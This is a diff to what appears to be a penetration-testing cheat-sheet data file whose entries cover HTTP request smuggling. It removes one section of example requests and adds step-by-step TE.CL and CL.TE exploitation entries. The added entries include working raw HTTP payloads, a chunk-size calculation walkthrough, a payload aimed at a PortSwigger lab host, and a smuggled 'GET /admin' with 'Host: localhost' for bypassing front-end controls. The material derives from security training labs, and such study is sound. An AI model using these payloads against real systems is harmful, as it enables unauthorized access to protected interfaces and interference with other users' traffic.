@@ -200,7 +200,7 @@ Connection state attacks exploit the fact that a reverse proxy/front-end only va
                 title: "'HTTP request smuggling' attack",
                 explanation: "HTTP request smuggling is a technique for interfering with the way a web site processes sequences of HTTP requests that are received from one or more users.",
                 language: "language-markdown",
-                command: "HTTP request smuggling # detection, http/ 1.1",
+                command: "HTTP request smuggling # detection, obfuscation & variations, http/ 1.1",
                 command_variation: `##### REFERENCE:
 https://portswigger.net/web-security/request-smuggling#what-is-http-request-smuggling
  
@@ -214,7 +214,7 @@ should always be complete, whereas the back-end request can be smuggled (incompl
 - \`TE.TE\`: the front-end and back-end servers both support the Transfer-Encoding header, but one of the servers can be induced not to process it by obfuscating the header in some way. 
 
 - Ensure that you are using http/1.1 in your request (update within burp)
-- ensure that the "Update Content-Length" option is unchecked (update within burp)
+- ensure that the "Update Content-Length" option is unchecked for TE.TE and TE.CL (update within burp)
 
 ##### -  1. START identifying HTTP request smuggling vulnerabilities
 > Detect
@@ -242,113 +242,11 @@ should always be complete, whereas the back-end request can be smuggled (incompl
 |\t|--socket poison (backend)\t------>\tCL.TE
 
 ##### - END identifying HTTP request smuggling vulnerabilities
+##### - START variations and obfuscation manners of the Transfer-Encoding header
+**A. Variations:**
+- [ ] 403/401 page? Try adding an extra 'Host: localhost' header to to the smuggled request
 
-##### -  2. START CONFIRMING HTTP request smuggling vulnerabilities
-
-**A. Confirming CL.TE vulnerabilities**
-In order to confirm a CL.TE vulnerability, you would send an attack request like this:
-
-\`\`\`
-POST /search HTTP/1.1
-Host: vulnerable-website.com
-Content-Type: application/x-www-form-urlencoded
-Content-Length: 49
-Transfer-Encoding: chunked
-
-e
-q=smuggling&x=
-0
-
-GET /404 HTTP/1.1
-Foo: x
-\`\`\`
-
-If the attack is succesfull, this will cause the subsequent "normal" request to look like this:
-
-\`\`\`
-GET /404 HTTP/1.1
-Foo: xPOST /search HTTP/1.1
-Host: vulnerable-website.com
-Content-Type: application/x-www-form-urlencoded
-Content-Length: 11
-
-q=smuggling
-\`\`\`
-Since this request now contains an invalid URL, the server will respond with status code 404, indicating that the attack request did indeed interfere with it. 
-
-**B. Confirming TE.CL vulnerabilities**
-In order to confirm a TE.CL vulnerability, you would send an attack request like this:
-
-\`\`\`
-POST /search HTTP/1.1
-Host: vulnerable-website.com
-Content-Type: application/x-www-form-urlencoded
-Content-Length: 4
-Transfer-Encoding: chunked
-
-7c
-GET /404 HTTP/1.1
-Host: vulnerable-website.com
-Content-Type: application/x-www-form-urlencoded
-Content-Length: 144
-
-x=
-0
-\`\`\`
-
-If the attack is succesfull, this will cause the subsequent "normal" request to look like this:
-\`\`\`
-GET /404 HTTP/1.1
-Host: vulnerable-website.com
-Content-Type: application/x-www-form-urlencoded
-Content-Length: 146
-
-x=
-0
-
-POST /search HTTP/1.1
-Host: vulnerable-website.com
-Content-Type: application/x-www-form-urlencoded
-Content-Length: 11
-
-q=smuggling
-\`\`\`
-
-##### - END CONFIRMING HTTP request smuggling vulnerabilities
-
-##### - 3. START EXAMPLES
-
-**A. CL.TE attack:**
-The front-end server processes the Content-Length header and determines that the request body is 13 bytes long, up to the end of SMUGGLED. This request is forwarded on to the back-end server.
-
-The back-end server processes the Transfer-Encoding header, and so treats the message body as using chunked encoding. It processes the first chunk, which is stated to be zero length, and so is treated as terminating the request. The following bytes, SMUGGLED, are left unprocessed, and the back-end server will treat these as being the start of the next request in the sequence. 
-\`\`\` 
-POST / HTTP/1.1
-Host: vulnerable-website.com
-Content-Length: 13
-Transfer-Encoding: chunked
-
-0\\r\\n
-
-SMUGGLED\\r\\n
-\`\`\`
-
-**B. TE.CL attack:**
-The front-end server processes the Transfer-Encoding header, and so treats the message body as using chunked encoding. It processes the first chunk, which is stated to be 8 bytes long, up to the start of the line following SMUGGLED. It processes the second chunk, which is stated to be zero length, and so is treated as terminating the request. This request is forwarded on to the back-end server.
-
-The back-end server processes the Content-Length header and determines that the request body is 3 bytes long, up to the start of the line following 8. The following bytes, starting with SMUGGLED, are left unprocessed, and the back-end server will treat these as being the start of the next request in the sequence. 
-\`\`\`
-POST / HTTP/1.1
-Host: vulnerable-website.com
-Content-Length: 3
-Transfer-Encoding: chunked
-
-8
-SMUGGLED
-0
-\`\`\`
-
-**C. TE.TE behavior: obfuscating the TE header:**
+**B. TE.TE behavior: obfuscating the TE header:**
 Here, the front-end and back-end servers both support the Transfer-Encoding header, but one of the servers can be induced not to process it by obfuscating the header in some way.
 
 There are potentially endless ways to obfuscate the Transfer-Encoding header. For example:
@@ -370,8 +268,7 @@ X: X[\\n]Transfer-Encoding: chunked
 Transfer-Encoding
 : chunked
 \`\`\` 
-
-##### - END EXAMPLES`
+##### - END variations and obfuscation manners of the Transfer-Encoding header`
             },
             {
                 title: "'HTTP request smuggling' attack - TE.TE > TE.CL",
@@ -472,17 +369,144 @@ x=1\\r\\n
 0\\r\\n
 \\r\\n
 \`\`\`
+##### END EXPLOITATION`
+            },
+            {
+                title: "'HTTP request smuggling' attack - TE.CL",
+                explanation: "Use 'HTTP' request smuggling to exploit a TE.CL vulnerability",
+                language: "language-markdown",
+                command: "HTTP request smuggling # TE.CL exploitation, http/ 1.1",
+                command_variation: `##### REQUIREMENTS:
+- Front-end supports Transfer-encoding, while the backend supports the Content length.
+ 
+##### REFERENCE:
+- https://portswigger.net/web-security/request-smuggling/exploiting/lab-bypass-front-end-controls-te-cl
+ 
+##### DESCRIPTION:
+By sending a correct \`Transfer-Encoding: chunked\` header and a \`Content-Length\` header. The front-end processes the chunked body, while the back-end processes the Content-Length.
+ 
+##### START EXPLOITATION
+**1. Proof of concept**
+ 
+\`\`\`http
+POST / HTTP/1.1
+Host: <TARGET>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 3
+Transfer-Encoding: chunked
+\\r\\n
+1\\r\\n
+G\\r\\n
+0\\r\\n
+\\r\\n
 \`\`\`
-Front-end (chunked)\t\t\t\t\tBack-end (Content-Length: 4)
-|\t\t\t\t\t\t\t\t\t|
-|\tchunk "5c" -> reads 92 bytes\t\t|\treads 4 bytes: "5c\\r\\n"
-|\tchunk "0" -> end\t\t\t\t\t|\tleftover: "GPOST / HTTP/1.1..."
-|\tforwards all to back-end\t\t\t|\tparses leftover as NEW request
-|\t\t\t\t\t\t\t\t\t|
-|\t\t\t\t\t\t\t\t\t|\t--> "Unrecognized method GPOST"
+
+**2. - Build the smuggled request**
+\`\`\`
+A.\tCalculate smuggled body Content-Length
+|
+|\tbody = 10 bytes + 1 byte = 11 bytes for the Content-Length (captures start of next request)
+
+\\r\\n
+x=1\\r\\n
+0\\r\\n
+\\r\\n
+
+B.\tCalculate chunk size (hex)
+|
+|\tselect everything from GPOST up to and including x=1 which equals 92 bytes --> 0x5c
+
+GPOST / HTTP/1.1\\r\\n
+Content-Type: application/x-www-form-urlencoded\\r\\n
+Content-Length: 11\\r\\n
+\\r\\n
+x=1
+
+C.\tSet outer Content-Length (first POST request) above the GPOST
+|
+<...>
+Content-Length: 4
+Transfer-Encoding: chunked
+
+5c\\r\\n
+GPOST
+<...>
+\`\`\`
+**3. - Final payload**
+\`\`\`http
+POST / HTTP/1.1
+Host: 0ab9001b0350b9c680a6f312009b00e5.web-security-academy.net
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 4
+Transfer-Encoding: chunked
+\\r\\n
+5c\\r\\n
+GPOST / HTTP/1.1
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 11
+\\r\\n
+x=1\\r\\n
+0\\r\\n
+\\r\\n
 \`\`\`
 ##### END EXPLOITATION`
             },
+            {
+                title: "'HTTP request smuggling' attack - CL.TE",
+                explanation: "Use 'HTTP' request smuggling to exploit a CL.TE vulnerability",
+                language: "language-markdown",
+                command: "HTTP request smuggling # CL.TE exploitation, http/ 1.1",
+                command_variation: `##### REQUIREMENTS:
+- Front-end supports Content-length, while the backend supports the Transfer-Encoding header.
+ 
+##### REFERENCE:
+- https://portswigger.net/web-security/request-smuggling/exploiting/lab-bypass-front-end-controls-cl-te
+ 
+##### DESCRIPTION:
+By sending a correct \`Transfer-Encoding: chunked\` header and a \`Content-Length\` header. The front-end processes the Content-Length, while the back-end processes the Transfer-Encoding header.
+ 
+##### START EXPLOITATION
+**1. Proof of concept**
+After sending this request, issue any normal follow-up request. If the response returns a 404, the smuggling was successful.
+\`\`\`http
+POST / HTTP/1.1
+Host: <TARGET>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: <AUTO_GENERATED_BY_BURP>
+Transfer-Encoding: chunked
+\\r\\n
+3\\r\\n
+abc\\r\\n
+0\\r\\n
+\\r\\n
+GET /404 HTTP/1.1
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 3
+\\r\\n
+x=
+\`\`\`
+**2. - Final payload**
+In the request below, a GET /admin request is smuggled via the POST body. The x= at the end serves as a dummy body, which allows the smuggled request to include its own Host header without it being interpreted as part of the original request.
+\`\`\`
+POST / HTTP/1.1
+Host: <TARGET>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: <AUTO_GENERATED_BY_BURP>
+Transfer-Encoding: chunked
+\\r\\n
+3\\r\\n
+abc\\r\\n
+0\\r\\n
+\\r\\n
+GET /admin HTTP/1.1
+Host: localhost
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 3
+\\r\\n
+x=
+\`\`\`
+##### END EXPLOITATION`
+            }
 
             // {
             //     title: "'<...>' attack",
